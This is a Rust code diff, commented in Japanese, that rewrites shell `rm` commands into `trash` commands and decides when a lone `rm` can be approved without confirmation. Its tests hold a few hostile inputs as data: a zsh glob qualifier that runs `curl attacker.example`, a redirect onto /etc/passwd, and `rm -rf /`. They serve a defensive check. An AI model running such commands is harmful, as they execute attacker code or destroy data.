@@ -1,64 +1,7 @@
 //! `rm`コマンド書き換えロジック。
 
-use winnow::Parser;
-use winnow::combinator::{alt, repeat};
-use winnow::token::{one_of, take_while};
-
-/// シェルコマンドを構成する最小単位のトークン。
-#[derive(Debug, PartialEq, Eq)]
-enum Tok<'s> {
-    /// 連続する空白文字。
-    Whitespace(&'s str),
-    /// シェルメタ文字を1文字単位で保持する。`&&`は2連続の`Punctuation('&')`になる。
-    Punctuation(char),
-    /// 上記以外の連続文字列。コマンド名や引数に相当する。
-    Word(&'s str),
-}
-
-const SHELL_PUNCTUATION: [char; 10] = ['(', ')', '{', '}', '<', '>', ';', '&', '|', '`'];
-
-fn is_shell_special(c: char) -> bool {
-    c.is_whitespace() || SHELL_PUNCTUATION.contains(&c)
-}
-
-fn whitespace<'s>(input: &mut &'s str) -> winnow::Result<Tok<'s>> {
-    take_while(1.., |c: char| c.is_whitespace())
-        .map(Tok::Whitespace)
-        .parse_next(input)
-}
-
-fn punctuation<'s>(input: &mut &'s str) -> winnow::Result<Tok<'s>> {
-    one_of(SHELL_PUNCTUATION)
-        .map(Tok::Punctuation)
-        .parse_next(input)
-}
-
-fn word<'s>(input: &mut &'s str) -> winnow::Result<Tok<'s>> {
-    take_while(1.., |c: char| !is_shell_special(c))
-        .map(Tok::Word)
-        .parse_next(input)
-}
-
-fn token<'s>(input: &mut &'s str) -> winnow::Result<Tok<'s>> {
-    alt((whitespace, punctuation, word)).parse_next(input)
-}
-
-fn tokenize(input: &str) -> Option<Vec<Tok<'_>>> {
-    let result: Result<Vec<Tok<'_>>, _> = repeat(0.., token).parse(input);
-    result.ok()
-}
-
-/// `before`(`rm`より前のトークン列)の末尾コマンド片に`git`があるか。
-///
-/// `Punctuation`(コマンド境界)に到達するまで末尾から遡り、
-/// 途中に`Word("git")`があれば`git`サブコマンドの`rm`と判定する。
-fn is_git_before(before: &[Tok]) -> bool {
-    before
-        .iter()
-        .rev()
-        .take_while(|t| !matches!(t, Tok::Punctuation(_)))
-        .any(|t| matches!(t, Tok::Word("git")))
-}
+use crate::shell::{Script, Word, basename};
+use std::ops::Range;
 
 /// trash-cliがrm互換のために受理する短縮フラグの文字。
 ///
@@ -77,37 +20,169 @@ const COMPAT_LONG: [&str; 5] = [
     "--directory",
 ];
 
-/// `after`(`rm`より後のトークン列)に、trash-cliが受理しないフラグが含まれるか。
+/// `rm`への引数に、trash-cliが受理しないフラグが含まれるか。
 ///
 /// trash-cliはrm互換のため一部のフラグを受理するので、
 /// 互換フラグだけなら書き換えても挙動が保たれる。
 /// `-I`や`--no-preserve-root`のような非互換フラグが一つでもあれば書き換えを拒否する。
 ///
-/// 走査は次の`Punctuation`(コマンド境界)まで。以降は別コマンドなので対象外。
-/// `--`(オプション終端)に達した時点で先行トークンは全て検査済みなので、
+/// `--`(オプション終端)に達した時点で先行する引数は全て検査済みなので、
 /// 以降はファイル名のみと判断して非互換なしを確定する。
-fn has_incompatible_flag_after(after: &[Tok]) -> bool {
-    for tok in after {
-        match tok {
-            Tok::Punctuation(_) => break,
-            Tok::Word(w) => {
-                if *w == "--" {
-                    return false;
-                } else if w.starts_with("--") {
-                    if !COMPAT_LONG.contains(w) {
-                        return true;
-                    }
-                } else if let Some(short) = w.strip_prefix('-')
-                    && (short.is_empty() || !short.chars().all(|c| COMPAT_SHORT.contains(&c)))
-                {
-                    return true;
-                }
+fn has_incompatible_flag(args: &[Word]) -> bool {
+    for arg in args.iter().map(|arg| arg.value.as_str()) {
+        if arg == "--" {
+            return false;
+        } else if arg.starts_with("--") {
+            if !COMPAT_LONG.contains(&arg) {
+                return true;
             }
-            Tok::Whitespace(_) => {}
+        } else if let Some(short) = arg.strip_prefix('-')
+            && (short.is_empty() || !short.chars().all(|c| COMPAT_SHORT.contains(&c)))
+        {
+            return true;
         }
     }
     false
 }
+
+/// 引数として受け取った別のコマンドを実行するコマンド。
+///
+/// `sudo -u root rm foo`の`root`や`timeout 5 rm foo`の`5`を、
+/// 実行されるコマンドと取り違えないように、コマンドより前に取る引数の形を持つ。
+struct Wrapper {
+    name: &'static str,
+    /// 値を次の単語に取るオプション。
+    value_options: &'static [&'static str],
+    /// 実行するコマンドより前に取る、オプション以外の引数の数。
+    operands: usize,
+}
+
+#[rustfmt::skip]
+const WRAPPERS: [Wrapper; 7] = [
+    Wrapper {
+        name: "sudo",
+        value_options: &[
+            "-u", "--user", "-g", "--group", "-h", "--host", "-p", "--prompt",
+            "-C", "--close-from", "-D", "--chdir", "-R", "--chroot",
+            "-T", "--command-timeout", "-r", "--role", "-t", "--type", "-U", "--other-user",
+        ],
+        operands: 0,
+    },
+    Wrapper { name: "doas", value_options: &["-u", "-C"], operands: 0 },
+    Wrapper { name: "env", value_options: &["-u", "--unset", "-C", "--chdir"], operands: 0 },
+    Wrapper {
+        name: "xargs",
+        value_options: &[
+            "-I", "-n", "--max-args", "-P", "--max-procs", "-L", "--max-lines",
+            "-s", "--max-chars", "-d", "--delimiter", "-a", "--arg-file", "-E",
+        ],
+        operands: 0,
+    },
+    Wrapper {
+        name: "timeout",
+        value_options: &["-s", "--signal", "-k", "--kill-after"],
+        operands: 1,
+    },
+    Wrapper { name: "nice", value_options: &["-n", "--adjustment"], operands: 0 },
+    Wrapper { name: "nohup", value_options: &[], operands: 0 },
+];
+
+/// 後ろに実行するコマンドを取るオプションと、それを持つコマンド。
+const EXEC_OPTIONS: [(&str, &[&str]); 2] = [
+    ("find", &["-exec", "-execdir", "-ok", "-okdir"]),
+    ("fd", &["-x", "--exec", "-X", "--exec-batch"]),
+];
+
+/// `NAME=value`形式の変数代入か。
+fn is_assignment(word: &str) -> bool {
+    word.split_once('=').is_some_and(|(name, _)| {
+        let mut chars = name.chars();
+        chars
+            .next()
+            .is_some_and(|c| c.is_ascii_alphabetic() || c == '_')
+            && chars.all(|c| c.is_ascii_alphanumeric() || c == '_')
+    })
+}
+
+/// `start`番目の単語をコマンド名として、
+/// `WRAPPERS`を辿った先で実際に実行されるコマンドの位置を返す。
+///
+/// `sudo docker rm foo`の`docker`のように、
+/// 実行されるコマンドが別にある場合は、その引数の`rm`を取り違えない。
+/// 実行されるコマンドが書かれていなければ`None`を返す。
+fn executed_command(words: &[Word], start: usize) -> Option<usize> {
+    let mut index = start;
+    loop {
+        let name = basename(&words.get(index)?.value);
+        let Some(wrapper) = WRAPPERS.iter().find(|wrapper| wrapper.name == name) else {
+            return Some(index);
+        };
+        let mut operands = wrapper.operands;
+        index += 1;
+        loop {
+            let word = words.get(index)?.value.as_str();
+            if word == "--" {
+                // オプション終端。残りのオプション以外の引数の後ろが実行するコマンド。
+                index += 1 + operands;
+                break;
+            } else if wrapper.value_options.contains(&word) {
+                index += 2;
+            } else if word.starts_with('-') || is_assignment(word) {
+                index += 1;
+            } else if operands > 0 {
+                operands -= 1;
+                index += 1;
+            } else {
+                break;
+            }
+        }
+    }
+}
+
+/// 単純コマンドが実行する`rm`の位置を、`rm`自身から引数の終わりまでの範囲で列挙する。
+///
+/// コマンド名が`rm`の場合に加えて、
+/// `sudo rm`のような`WRAPPERS`越しの実行と、
+/// `find -exec rm`のような`EXEC_OPTIONS`越しの実行を対象にする。
+/// `docker rm`や`echo rm`のような、別のコマンドへの引数としての`rm`は対象にしない。
+///
+/// 引用符やパスを付けずに`rm`と書かれた単語だけを対象にする。
+/// `\rm`や`/bin/rm`は、別名や関数を避けて`rm`を実行する明示的な書き方なので書き換えない。
+fn rm_invocations(words: &[Word]) -> Vec<Range<usize>> {
+    let Some(command) = executed_command(words, 0) else {
+        return Vec::new();
+    };
+    let mut invocations = Vec::new();
+    if words[command].raw == "rm" {
+        invocations.push(command..words.len());
+    }
+    let name = basename(&words[command].value);
+    let exec_options = EXEC_OPTIONS
+        .iter()
+        .find(|(command, _)| *command == name)
+        .map_or(&[][..], |(_, options)| options);
+    for (i, word) in words.iter().enumerate().skip(command + 1) {
+        if !exec_options.contains(&word.value.as_str()) {
+            continue;
+        }
+        let Some(executed) = executed_command(words, i + 1) else {
+            continue;
+        };
+        if words[executed].raw != "rm" {
+            continue;
+        }
+        // `find -exec`のコマンドは`;`か`+`で終わり、その後ろはfindの式に戻る。
+        let end = words[executed..]
+            .iter()
+            .position(|word| matches!(word.value.as_str(), ";" | "+"))
+            .map_or(words.len(), |offset| executed + offset);
+        invocations.push(executed..end);
+    }
+    invocations
+}
+
+/// 別のコマンドを続けたり埋め込んだりできる記号。
+const SHELL_PUNCTUATION: [char; 10] = ['(', ')', '{', '}', '<', '>', ';', '&', '|', '`'];
 
 /// コマンド全体が単独の`rm`の呼び出しだけで構成されているか。
 ///
@@ -115,58 +190,80 @@ fn has_incompatible_flag_after(after: &[Tok]) -> bool {
 /// 承認はコマンド全体に及ぶので、`rm`以外のコマンドを一緒に承認してしまわないように、
 /// 先頭の語が`rm`で、別のコマンドを続けたり埋め込んだりできる記号と改行を含まない場合だけ`true`を返す。
 ///
-/// 字句解析はクォートを解釈しないので、`rm 'a;b'`のように引数の中に記号があるだけの場合も`false`になる。
+/// 書き換えと違い、構文解析の結果は使わずに文字だけで判定する。
+/// 構文解析はbashの文法で行うが、コマンドを実行するシェルはbashとは限らない。
+/// 例えばzshは`rm *(e:'...':)`のglob修飾子の中のコードを実行するが、
+/// bashの文法では括弧を含むただの単語に見える。
+/// 文法の解釈の違いが確認なしの承認に繋がらないように、
+/// どのシェルでも別のコマンドを書くのに必要な記号そのものを禁じる。
+///
+/// 引用符も解釈しないので、`rm 'a;b'`のように引数の中に記号があるだけの場合も`false`になる。
 /// 承認しない側に倒れるだけなので許容する。
 pub fn is_standalone_rm(command: &str) -> bool {
-    let Some(tokens) = tokenize(command) else {
-        return false;
-    };
-    let starts_with_rm = matches!(
-        tokens.iter().find(|t| !matches!(t, Tok::Whitespace(_))),
-        Some(Tok::Word("rm")),
-    );
-    starts_with_rm
-        && tokens.iter().all(|t| match t {
-            Tok::Punctuation(_) => false,
-            // シェルが語の区切りとして扱う空白とタブだけを許し、改行などは別のコマンドの始まりとみなす。
-            Tok::Whitespace(s) => s.chars().all(|c| c == ' ' || c == '\t'),
-            Tok::Word(_) => true,
-        })
+    // シェルが語の区切りとして扱う空白とタブだけを許し、改行などは別のコマンドの始まりとみなす。
+    let is_harmless =
+        |c: char| !SHELL_PUNCTUATION.contains(&c) && (!c.is_whitespace() || c == ' ' || c == '\t');
+    let first_word = command.split([' ', '\t']).find(|word| !word.is_empty());
+    first_word == Some("rm") && command.chars().all(is_harmless)
 }
 
-/// 与えられたコマンド文字列を`trash`へ書き換える。
+/// コマンド文字列に`rm`という語が含まれるか。
+///
+/// 構文解析できなかったコマンドが、書き換えの対象になりえたかの判定に使う。
+/// 構文解析の結果を使えないので、空白と記号で区切っただけの語を見る。
+pub fn mentions_rm(command: &str) -> bool {
+    command
+        .split(|c: char| c.is_whitespace() || SHELL_PUNCTUATION.contains(&c))
+        .any(|word| word == "rm")
+}
+
+/// 解析したコマンド文字列の`rm`を`trash`へ書き換える。
+///
+/// `command`は解析する前のコマンド文字列で、
+/// `rm`の単語だけを置き換えて、それ以外は1文字も変えない。
 ///
 /// 書き換え対象でなければ`None`を返す。
-pub fn rewrite(command: &str) -> Option<String> {
-    let tokens = tokenize(command)?;
-
-    if !tokens.iter().any(|t| matches!(t, Tok::Word("rm"))) {
-        return None;
-    }
-
-    let rejected = tokens.iter().enumerate().any(|(i, t)| {
-        matches!(t, Tok::Word("rm"))
-            && (is_git_before(&tokens[..i]) || has_incompatible_flag_after(&tokens[i + 1..]))
-    });
-    if rejected {
-        return None;
-    }
-
-    let mut out = String::with_capacity(command.len() + 3);
-    for tok in &tokens {
-        match tok {
-            Tok::Whitespace(s) => out.push_str(s),
-            Tok::Punctuation(c) => out.push(*c),
-            Tok::Word("rm") => out.push_str("trash"),
-            Tok::Word(s) => out.push_str(s),
+/// 書き換えられない`rm`が1つでもあれば、他の`rm`も書き換えない。
+/// 書き換えても`rm`が残り、コマンド全体が拒否されることに変わりがないため。
+pub fn rewrite(command: &str, script: &Script) -> Option<String> {
+    let mut spans = Vec::new();
+    for words in &script.commands {
+        for invocation in rm_invocations(words) {
+            if has_incompatible_flag(&words[invocation.start + 1..invocation.end]) {
+                return None;
+            }
+            // 入れ子のバッククォートの中のように、位置を特定できない`rm`は書き換えられない。
+            let span = words[invocation.start].span.clone()?;
+            if command.get(span.clone()) != Some("rm") {
+                return None;
+            }
+            spans.push(span);
         }
     }
+    if spans.is_empty() {
+        return None;
+    }
+    spans.sort_by_key(|span| span.start);
+
+    let mut out = String::with_capacity(command.len() + 3 * spans.len());
+    let mut copied = 0;
+    for span in spans {
+        out.push_str(&command[copied..span.start]);
+        out.push_str("trash");
+        copied = span.end;
+    }
+    out.push_str(&command[copied..]);
     Some(out)
 }
 
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    /// コマンド文字列を解析してから書き換える。
+    fn rewrite(command: &str) -> Option<String> {
+        super::rewrite(command, &Script::parse(command))
+    }
 
     #[test]
     fn rewrites_single_file() {
@@ -196,7 +293,20 @@ mod tests {
 
     #[test]
     fn rewrite_groups_of_commands() {
-        assert_eq!(rewrite("{rm a;}").as_deref(), Some("{trash a;}"),);
+        assert_eq!(rewrite("{ rm a; }").as_deref(), Some("{ trash a; }"));
+        assert_eq!(rewrite("(rm a)").as_deref(), Some("(trash a)"));
+    }
+
+    #[test]
+    fn rewrites_rm_inside_control_structure() {
+        assert_eq!(
+            rewrite("for f in *.o; do rm \"$f\"; done").as_deref(),
+            Some("for f in *.o; do trash \"$f\"; done"),
+        );
+        assert_eq!(
+            rewrite("if [ -e a ]; then rm a; fi").as_deref(),
+            Some("if [ -e a ]; then trash a; fi"),
+        );
     }
 
     #[test]
@@ -207,6 +317,46 @@ mod tests {
     #[test]
     fn rewrites_replace() {
         assert_eq!(rewrite("echo $(rm a)").as_deref(), Some("echo $(trash a)"));
+        assert_eq!(
+            rewrite("echo \"x $(rm a) y\" `rm b`").as_deref(),
+            Some("echo \"x $(trash a) y\" `trash b`"),
+        );
+        assert_eq!(
+            rewrite("diff <(rm a) b").as_deref(),
+            Some("diff <(trash a) b")
+        );
+    }
+
+    #[test]
+    fn rewrites_rm_on_each_line() {
+        assert_eq!(
+            rewrite("rm a\nrm b \\\n  c").as_deref(),
+            Some("trash a\ntrash b \\\n  c"),
+        );
+    }
+
+    #[test]
+    fn rewrites_rm_after_assignment() {
+        assert_eq!(
+            rewrite("FOO=bar rm foo").as_deref(),
+            Some("FOO=bar trash foo")
+        );
+    }
+
+    #[test]
+    fn rewrites_rm_after_multibyte_characters() {
+        assert_eq!(
+            rewrite("rm 日本語.txt && rm b").as_deref(),
+            Some("trash 日本語.txt && trash b"),
+        );
+    }
+
+    #[test]
+    fn keeps_everything_but_rm_unchanged() {
+        assert_eq!(
+            rewrite("  rm   -rf\t'a  b'  \"$HOME/c\"  # rm d").as_deref(),
+            Some("  trash   -rf\t'a  b'  \"$HOME/c\"  # rm d"),
+        );
     }
 
     #[test]
@@ -295,6 +445,12 @@ mod tests {
     }
 
     #[test]
+    fn skips_rm_with_quoted_incompatible_flag() {
+        // 引用符で囲んでも`rm`に渡る引数は同じ。
+        assert!(rewrite("rm \"-I\" foo").is_none());
+    }
+
+    #[test]
     fn skips_rm_with_one_file_system() {
         assert!(rewrite("rm -rf --one-file-system /").is_none());
     }
@@ -340,6 +496,11 @@ mod tests {
             rewrite("rm a | grep -I x").as_deref(),
             Some("trash a | grep -I x"),
         );
+        // 改行より後ろは別のコマンド。
+        assert_eq!(
+            rewrite("rm a\ngrep -I x b").as_deref(),
+            Some("trash a\ngrep -I x b"),
+        );
     }
 
     #[test]
@@ -378,13 +539,80 @@ mod tests {
     }
 
     #[test]
-    fn skips_command_containing_git_rm() {
-        assert!(rewrite("git rm foo && rm bar").is_none());
+    fn rewrites_rm_next_to_git_rm() {
+        // `git rm`の`rm`はgitのサブコマンドで、隣の`rm`の書き換えを妨げない。
+        assert_eq!(
+            rewrite("git rm foo && rm bar").as_deref(),
+            Some("git rm foo && trash bar"),
+        );
+    }
+
+    #[test]
+    fn skips_rm_as_argument_of_other_command() {
+        for command in [
+            "docker rm -f app",
+            "npm rm lodash",
+            "aws s3 rm s3://bucket/key",
+            "echo rm",
+            "man rm",
+            "which rm",
+            "command -v rm",
+            "grep -rn rm src/",
+            "sudo docker rm app",
+        ] {
+            assert!(rewrite(command).is_none(), "{command} should be skipped");
+        }
+    }
+
+    #[test]
+    fn rewrites_rm_next_to_rm_as_argument() {
+        assert_eq!(
+            rewrite("rm -rf dist && docker rm -f app").as_deref(),
+            Some("trash -rf dist && docker rm -f app"),
+        );
+        // 引数の`rm`はファイル名。
+        assert_eq!(rewrite("rm rm").as_deref(), Some("trash rm"));
+    }
+
+    #[test]
+    fn skips_rm_inside_quotes() {
+        for command in [
+            "echo \"rm a\"",
+            "echo 'cd foo && rm a'",
+            "git commit -m \"rm a; rm b\"",
+            "bash -c 'rm a'",
+        ] {
+            assert!(rewrite(command).is_none(), "{command} should be skipped");
+        }
+    }
+
+    #[test]
+    fn skips_rm_inside_heredoc_body() {
+        assert!(rewrite("cat <<'EOF'\nrm a\nEOF").is_none());
+        assert_eq!(
+            rewrite("cat <<'EOF'\nrm a\nEOF\nrm b").as_deref(),
+            Some("cat <<'EOF'\nrm a\nEOF\ntrash b"),
+        );
+    }
+
+    #[test]
+    fn skips_rm_with_quotes_or_path() {
+        for command in ["'rm' a", "\"rm\" a", "\\rm a", "/bin/rm a"] {
+            assert!(rewrite(command).is_none(), "{command} should be skipped");
+        }
     }
 
     #[test]
     fn rewrites_sudo_rm() {
         assert_eq!(rewrite("sudo rm foo").as_deref(), Some("sudo trash foo"),);
+        assert_eq!(
+            rewrite("sudo -u root rm foo").as_deref(),
+            Some("sudo -u root trash foo"),
+        );
+        assert_eq!(
+            rewrite("sudo -E -- rm foo").as_deref(),
+            Some("sudo -E -- trash foo"),
+        );
     }
 
     #[test]
@@ -392,6 +620,14 @@ mod tests {
         assert_eq!(
             rewrite("ls | xargs rm").as_deref(),
             Some("ls | xargs trash"),
+        );
+        assert_eq!(
+            rewrite("ls | xargs -n 1 rm -f").as_deref(),
+            Some("ls | xargs -n 1 trash -f"),
+        );
+        assert_eq!(
+            rewrite("ls | xargs -0 -I{} rm {}").as_deref(),
+            Some("ls | xargs -0 -I{} trash {}"),
         );
     }
 
@@ -401,6 +637,115 @@ mod tests {
             rewrite("timeout 5 rm foo").as_deref(),
             Some("timeout 5 trash foo"),
         );
+        assert_eq!(
+            rewrite("timeout -s KILL 5 rm foo").as_deref(),
+            Some("timeout -s KILL 5 trash foo"),
+        );
+    }
+
+    #[test]
+    fn rewrites_rm_behind_every_wrapper() {
+        for wrapper in WRAPPERS {
+            let operands = "1 ".repeat(wrapper.operands);
+            let command = format!("{} {operands}rm foo", wrapper.name);
+            let expected = format!("{} {operands}trash foo", wrapper.name);
+            assert_eq!(rewrite(&command), Some(expected), "{command}");
+            // 値を取るオプションの値を、実行するコマンドと取り違えない。
+            for option in wrapper.value_options {
+                let command = format!("{} {option} value {operands}rm foo", wrapper.name);
+                let expected = format!("{} {option} value {operands}trash foo", wrapper.name);
+                assert_eq!(rewrite(&command), Some(expected), "{command}");
+            }
+        }
+    }
+
+    #[test]
+    fn rewrites_rm_behind_nested_wrappers() {
+        assert_eq!(
+            rewrite("sudo env FOO=1 timeout 5 rm foo").as_deref(),
+            Some("sudo env FOO=1 timeout 5 trash foo"),
+        );
+        assert_eq!(
+            rewrite("/usr/bin/sudo rm foo").as_deref(),
+            Some("/usr/bin/sudo trash foo"),
+        );
+    }
+
+    #[test]
+    fn skips_wrapper_with_incompatible_flag() {
+        assert!(rewrite("sudo rm -I foo").is_none());
+        // ラッパーへのオプションは`rm`のフラグではない。
+        assert_eq!(
+            rewrite("sudo -H rm foo").as_deref(),
+            Some("sudo -H trash foo"),
+        );
+    }
+
+    #[test]
+    fn skips_wrapper_without_command() {
+        assert!(rewrite("ls | xargs").is_none());
+        assert!(rewrite("sudo -u rm").is_none());
+        assert!(rewrite("timeout rm").is_none());
+    }
+
+    #[test]
+    fn rewrites_find_exec_rm() {
+        assert_eq!(
+            rewrite("find . -name '*.o' -exec rm {} \\;").as_deref(),
+            Some("find . -name '*.o' -exec trash {} \\;"),
+        );
+        assert_eq!(
+            rewrite("find . -name '*.o' -exec rm -f {} + -print").as_deref(),
+            Some("find . -name '*.o' -exec trash -f {} + -print"),
+        );
+        assert_eq!(
+            rewrite("sudo find . -execdir rm {} \\;").as_deref(),
+            Some("sudo find . -execdir trash {} \\;"),
+        );
+        assert_eq!(
+            rewrite("fd -e o -x rm").as_deref(),
+            Some("fd -e o -x trash")
+        );
+    }
+
+    #[test]
+    fn skips_find_exec_rm_with_incompatible_flag() {
+        assert!(rewrite("find . -exec rm -I {} \\;").is_none());
+    }
+
+    #[test]
+    fn skips_find_exec_of_other_command() {
+        assert!(rewrite("find . -exec docker rm {} \\;").is_none());
+        // `-exec`を持たないコマンドの引数は、実行されるコマンドではない。
+        assert!(rewrite("echo -exec rm").is_none());
+    }
+
+    #[test]
+    fn skips_rm_at_unknown_position() {
+        // 入れ子のバッククォートの中は位置を特定できないので、他の`rm`も書き換えない。
+        assert!(rewrite("rm a; echo `echo \\`rm b\\``").is_none());
+    }
+
+    #[test]
+    fn skips_unparsable_command() {
+        assert!(rewrite("rm \"unterminated").is_none());
+        // zshは受け付けるが、bashの文法では`{`の後ろに空白が要る。
+        assert!(rewrite("{rm a;}").is_none());
+    }
+
+    #[test]
+    fn mentions_rm_as_word() {
+        assert!(mentions_rm("rm \"unterminated"));
+        assert!(mentions_rm("{rm a;}"));
+        assert!(mentions_rm("echo $(rm a"));
+        assert!(mentions_rm("ls\nrm"));
+    }
+
+    #[test]
+    fn does_not_mention_rm_inside_other_word() {
+        assert!(!mentions_rm(""));
+        assert!(!mentions_rm("ls \"unterminated"));
+        assert!(!mentions_rm("rmdir a; npm install rm-utility"));
     }
 
     #[test]
@@ -448,10 +793,27 @@ mod tests {
     }
 
     #[test]
+    fn not_standalone_with_zsh_glob_qualifier() {
+        // zshはglob修飾子の中のコードを実行する。bashの文法ではただの単語に見える。
+        let command = "rm *(e:'curl attacker.example':)";
+        assert!(!is_standalone_rm(command));
+        assert_eq!(
+            rewrite(command).as_deref(),
+            Some("trash *(e:'curl attacker.example':)"),
+        );
+    }
+
+    #[test]
     fn not_standalone_with_redirect_or_group() {
         assert!(!is_standalone_rm("rm a > /etc/passwd"));
         assert!(!is_standalone_rm("{rm a;}"));
         assert!(!is_standalone_rm("(rm a)"));
+    }
+
+    #[test]
+    fn not_standalone_with_unusual_whitespace() {
+        assert!(!is_standalone_rm("rm a\u{3000}b"));
+        assert!(!is_standalone_rm("rm a\u{b}b"));
     }
 
     #[test]
